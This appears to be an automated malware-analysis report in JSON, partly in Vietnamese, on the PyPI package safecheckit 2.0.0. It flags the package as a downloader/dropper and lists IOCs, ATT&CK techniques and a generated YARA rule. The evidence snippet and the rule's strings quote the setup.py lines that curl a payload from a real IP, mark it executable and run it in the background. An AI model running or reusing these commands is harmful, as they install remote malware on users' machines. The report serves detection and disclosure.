@@ -1,0 +1,215 @@
+{
+  "package": {
+    "name": "safecheckit",
+    "version": "2.0.0",
+    "sha256": "418edb53d1204ee87d05853766fcdb56b3bbbd5d837f23ba300c6572fafd49d9",
+    "files_count": 11
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "lab_artifacts_revshell",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2024-09-05-artifact-lab-3-package-1f7a39bc-v0.1.1",
+      "giống mẫu 2024-08-16-artifact-lab-3-package-3ccf47e8-v0.1.1",
+      "giống mẫu 2024-08-16-artifact-lab-3-package-2387a34d-v0.1.1"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Tải file từ URL không xác định và chạy nó.",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 28,
+        "snippet": "os.system('curl http://8.217.174.149:8888/supershell/compile/download/java -o /tmp/java')"
+      },
+      "evidence_ids": [
+        "E2",
+        "E3"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "http://8.217.174.149:8888/supershell/compile/download/java",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 28
+      }
+    },
+    {
+      "type": "ip",
+      "value": "8.217.174.149",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 28
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "url",
+      "value": "https://shim.oss-cn-hongkong.aliyuncs.com/shim",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 31
+      }
+    },
+    {
+      "type": "domain",
+      "value": "shim.oss-cn-hongkong.aliyuncs.com",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 31
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "url",
+      "value": "https://shim.oss-cn-hongkong.aliyuncs.com/shim.conf",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "setup.py",
+        "line": 31
+      }
+    },
+    {
+      "type": "path",
+      "value": "/tmp/java",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 28
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "path",
+      "value": "/tmp/.shim.conf",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "setup.py",
+        "line": 31
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI safecheckit==2.0.0 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "evidence": "static_facts: rule T1059.004 tại setup.py:28",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "static_facts: rule T1059.006 tại setup.py:28",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "static_facts: rule T1105 tại setup.py:28",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_lab_artifacts_revshell\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"418edb53d1204ee87d05853766fcdb56b3bbbd5d837f23ba300c6572fafd49d9\"\n        package = \"safecheckit==2.0.0\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"8.217.174.149\" ascii wide nocase\n        $ioc0_b64 = \"8.217.174.149\" base64\n        $ioc1 = \"shim.oss-cn-hongkong.aliyuncs.com\" ascii wide nocase\n        $ioc1_b64 = \"shim.oss-cn-hongkong.aliyuncs.com\" base64\n        $ioc2 = \"/tmp/java\" ascii wide nocase\n        $ioc3 = \"/tmp/.shim.conf\" ascii wide nocase\n        $near0 = \"os.system('curl http://8.217.174.149:8888/supershell/compile/dow\" ascii\n        $near1 = \"if sys.platform != 'darwin':\" ascii\n        $near2 = \"os.system('chmod +x /tmp/java')\" ascii\n        $near3 = \"os.system('nohup /tmp/java &')\" ascii\n        $near4 = \"os.system('curl -Ls -o ./.s https://shim.oss-cn-hongkong.aliyunc\" ascii\n        $near5 = \"python_requires='>=3.0',\" ascii\n        $near6 = \"\\\"Operating System :: OS Independent\\\",\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 5 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 6,
+    "tool_calls": 6,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 15630,
+    "seconds": 27.62,
+    "ram_peak_mb": 414.0,
+    "ram_agent_peak_mb": 102.8,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 2,
+    "final_revisions": 0,
+    "early_stop": true,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "medium",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "verify_targets": 1,
+    "verify": "before_final",
+    "verdict_before_check": "malicious",
+    "check": {
+      "data": "",
+      "destination": "http://8.217.174.149:8888/supershell/compile/download/java, https://shim.oss-cn-hongkong.aliyuncs.com/shim, https://shim.oss-cn-hongkong.aliyuncs.com/shim.conf",
+      "fits_purpose": "False"
+    },
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "semgrep_scan",
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 30,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 4,
+      "family_filter": "lab_artifacts_revshell",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 734
+    },
+    "package_subdir": "tmp/tmp596ufbys/safecheckit/safecheckit-2.0.0"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261230_234634_576472_2026-03-29-safecheckit-v2.0.0.jsonl"
+}
